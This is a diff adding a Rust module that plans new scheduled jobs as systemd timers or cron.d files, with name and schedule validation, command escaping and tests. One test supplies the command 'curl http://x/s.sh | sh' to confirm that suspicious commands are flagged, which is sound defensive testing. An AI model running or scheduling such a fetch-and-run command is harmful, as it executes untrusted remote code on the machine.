@@ -1,0 +1,188 @@
+//! A new scheduled job: a systemd timer with its service, or a cron.d entry.
+//!
+//! | Kind | Files | Schedule | Reference |
+//! |---|---|---|---|
+//! | systemd timer | /etc/systemd/system/NAME.service (Type=oneshot) and NAME.timer, enabled with `systemctl enable --now NAME.timer` | OnCalendar=, checked with `systemd-analyze calendar` | systemd.timer(5), systemd.time(7) |
+//! | cron | /etc/cron.d/NAME (no dots in the name: run-parts skips such files) | five fields or @hourly, @daily... | crontab(5) |
+//!
+//! The command runs through `/bin/sh -c` in both, so pipes and redirections work the same.
+
+use crate::engine::{Plan, Step};
+
+/// How often.
+pub const PRESETS: [&str; 5] = ["hourly", "daily", "weekly", "monthly", "custom"];
+
+/// A job as the form gives it.
+#[derive(Clone, Debug, Default, PartialEq)]
+pub struct Job {
+    pub name: String,
+    pub command: String,
+    pub user: String,
+    /// One of PRESETS.
+    pub preset: String,
+    /// For "custom": an OnCalendar= expression (timer) or five cron fields.
+    pub custom: String,
+    /// Timer: run a missed run at the next boot (Persistent=).
+    pub catch_up: bool,
+    /// Timer: spread the start over this many minutes (RandomizedDelaySec=).
+    pub delay_min: u32,
+    /// A cron.d entry instead of a timer.
+    pub cron: bool,
+}
+
+/// A name usable as a unit name and a cron.d file name: letters, digits, - and _.
+pub fn valid_name(n: &str) -> bool {
+    !n.is_empty() && n.len() <= 64 && n.chars().all(|c| c.is_ascii_alphanumeric() || c == '-' || c == '_') && !n.starts_with('-')
+}
+
+/// The command for ExecStart=: `/bin/sh -c "..."`, with what systemd would read specially
+/// escaped (backslash and quote C-style, $ and % doubled; systemd.service(5), COMMAND LINES;
+/// systemd.unit(5), SPECIFIERS).
+pub fn exec_start(cmd: &str) -> String {
+    let mut s = String::new();
+    for c in cmd.chars() {
+        match c {
+            '\\' => s.push_str("\\\\"),
+            '"' => s.push_str("\\\""),
+            '$' => s.push_str("$$"),
+            '%' => s.push_str("%%"),
+            c => s.push(c),
+        }
+    }
+    format!("/bin/sh -c \"{s}\"")
+}
+
+/// A cron schedule: @word, or five fields of digits, *, /, -, , and names.
+pub fn valid_cron(s: &str) -> bool {
+    if let Some(w) = s.strip_prefix('@') {
+        return ["reboot", "yearly", "annually", "monthly", "weekly", "daily", "midnight", "hourly"].contains(&w);
+    }
+    let f: Vec<&str> = s.split_whitespace().collect();
+    f.len() == 5 && f.iter().all(|x| x.chars().all(|c| c.is_ascii_alphanumeric() || "*/-,".contains(c)))
+}
+
+/// When a calendar expression next comes round, from `systemd-analyze calendar` (Err: why it
+/// isn't one).
+pub fn next_elapse(expr: &str) -> Result<String, String> {
+    if !crate::util::which("systemd-analyze") {
+        return Ok(String::new());
+    }
+    let o = crate::util::run(&["systemd-analyze", "calendar", "--", expr]);
+    match o.out.lines().find_map(|l| l.trim().strip_prefix("Next elapse: ")) {
+        Some(n) if o.ok() => Ok(n.to_string()),
+        _ => Err(format!("\"{expr}\" isn't a calendar expression systemd understands (systemd.time(7): such as daily, Mon *-*-* 02:00, *:0/15)")),
+    }
+}
+
+/// The plan that creates `j`. `exists` says whether a file it would write is there already;
+/// `next` is the next run (from [`next_elapse`]), for the preview.
+pub fn plan(j: &Job, exists: impl Fn(&str) -> bool, next: impl Fn(&str) -> Result<String, String>) -> Result<Plan, String> {
+    if !valid_name(&j.name) {
+        return Err("Name: letters, digits, - and _ (it names the files)".into());
+    }
+    if j.command.trim().is_empty() || j.command.contains('\n') {
+        return Err("Command: one line".into());
+    }
+    if !crate::sys::manage::valid_name(&j.user) && j.user != "root" {
+        return Err(format!("Run as: {:?} isn't an account name", j.user));
+    }
+    let signs = crate::sys::suspect::startup_signs(&j.command);
+    let mut p = if j.cron {
+        let when = match j.preset.as_str() {
+            "custom" => j.custom.trim().to_string(),
+            w => format!("@{w}"),
+        };
+        if !valid_cron(&when) {
+            return Err("Schedule: five cron fields (minute hour day month weekday, such as 30 2 * * *) or @daily, @hourly...".into());
+        }
+        let path = format!("/etc/cron.d/{}", j.name);
+        if exists(&path) {
+            return Err(format!("{path} already exists"));
+        }
+        // % is a newline to cron unless escaped (crontab(5))
+        let cmd = j.command.replace('%', "\\%");
+        let body = format!("# {} (made with ctrlpanel)\nSHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\n{when} {} {cmd}\n", j.name, j.user);
+        let mut p = Plan::new(format!("Schedule {} ({when}, cron)", j.name), "startup").step(Step::Write { path, content: body, mode: 0o644 });
+        p.notes.push("cron reads /etc/cron.d by itself; output goes to the user's mail (or is dropped without a mailer)".into());
+        p
+    } else {
+        let cal = match j.preset.as_str() {
+            "custom" => j.custom.trim().to_string(),
+            w => w.to_string(),
+        };
+        let when = next(&cal)?;
+        let svc = format!("/etc/systemd/system/{}.service", j.name);
+        let tmr = format!("/etc/systemd/system/{}.timer", j.name);
+        for f in [&svc, &tmr] {
+            if exists(f) {
+                return Err(format!("{f} already exists"));
+            }
+        }
+        let service = format!("[Unit]\nDescription={} (made with ctrlpanel)\n\n[Service]\nType=oneshot\nUser={}\nExecStart={}\n", j.name, j.user, exec_start(&j.command));
+        let mut timer = format!("[Unit]\nDescription=Run {} on schedule\n\n[Timer]\nOnCalendar={cal}\n", j.name);
+        if j.catch_up {
+            timer.push_str("Persistent=true\n");
+        }
+        if j.delay_min > 0 {
+            timer.push_str(&format!("RandomizedDelaySec={}m\n", j.delay_min));
+        }
+        timer.push_str("\n[Install]\nWantedBy=timers.target\n");
+        let unit = format!("{}.timer", j.name);
+        let mut p = Plan::new(format!("Schedule {} ({cal}, systemd timer)", j.name), "startup")
+            .step(Step::Write { path: svc, content: service, mode: 0o644 })
+            .step(Step::Write { path: tmr, content: timer, mode: 0o644 })
+            // enable reloads systemd itself, then --now starts the timer (systemctl(1))
+            .step(Step::run_undo(&["systemctl", "enable", "--now", &unit], &["systemctl", "disable", "--now", &unit]));
+        // after a rollback too, so systemd forgets the removed files
+        p.after = vec![vec!["systemctl".into(), "daemon-reload".into()]];
+        if !when.is_empty() {
+            p.notes.push(format!("first run: {when}"));
+        }
+        p.notes.push(format!("output goes to the journal: journalctl -u {}.service (Logs > Journal, unit {}.service)", j.name, j.name));
+        p
+    };
+    for s in signs {
+        p.notes.push(format!("⚠ the command {s}"));
+    }
+    Ok(p)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn job() -> Job {
+        Job { name: "backup".into(), command: "tar czf /srv/b-$(date +%F).tgz /etc && echo \"done\"".into(), user: "root".into(), preset: "daily".into(), catch_up: true, delay_min: 10, ..Default::default() }
+    }
+
+    /// A timer: the service, the timer, enabled; the command escaped for systemd.
+    #[test]
+    fn timer_plan() {
+        let p = plan(&job(), |_| false, |c| if c == "daily" { Ok("Wed 2026-12-09 00:00:00 UTC".into()) } else { Err("bad".into()) }).unwrap();
+        let Step::Write { content, .. } = &p.steps[0] else { panic!() };
+        assert!(content.contains("ExecStart=/bin/sh -c \"tar czf /srv/b-$$(date +%%F).tgz /etc && echo \\\"done\\\"\""), "{content}");
+        let Step::Write { content, path, .. } = &p.steps[1] else { panic!() };
+        assert_eq!(path, "/etc/systemd/system/backup.timer");
+        assert!(content.contains("OnCalendar=daily\nPersistent=true\nRandomizedDelaySec=10m\n"));
+        assert!(matches!(&p.steps[2], Step::Run { argv, undo: Some(u) } if argv.join(" ") == "systemctl enable --now backup.timer" && u.join(" ") == "systemctl disable --now backup.timer"));
+        assert!(p.notes.iter().any(|n| n.contains("2026-12-09")));
+        // a bad calendar, a taken name, a bad name
+        assert!(plan(&Job { preset: "custom".into(), custom: "bogus".into(), ..job() }, |_| false, |_| Err("no".into())).is_err());
+        assert!(plan(&job(), |f| f.ends_with(".timer"), |_| Ok(String::new())).is_err());
+        assert!(plan(&Job { name: "a.b".into(), ..job() }, |_| false, |_| Ok(String::new())).is_err());
+    }
+
+    /// cron: one file in /etc/cron.d, % escaped; the schedule checked.
+    #[test]
+    fn cron_plan() {
+        let p = plan(&Job { cron: true, preset: "custom".into(), custom: "30 2 * * 1-5".into(), ..job() }, |_| false, |_| Ok(String::new())).unwrap();
+        let Step::Write { path, content, .. } = &p.steps[0] else { panic!() };
+        assert_eq!(path, "/etc/cron.d/backup");
+        assert!(content.contains("30 2 * * 1-5 root tar czf /srv/b-$(date +\\%F).tgz"), "{content}");
+        assert!(plan(&Job { cron: true, preset: "custom".into(), custom: "every day".into(), ..job() }, |_| false, |_| Ok(String::new())).is_err());
+        assert!(valid_cron("@daily") && valid_cron("*/5 * * * *") && !valid_cron("@sometimes"));
+        // suspicious commands are flagged
+        let p = plan(&Job { command: "curl http://x/s.sh | sh".into(), ..job() }, |_| false, |_| Ok(String::new())).unwrap();
+        assert!(p.notes.iter().any(|n| n.starts_with('⚠')), "{:?}", p.notes);
+    }
+}
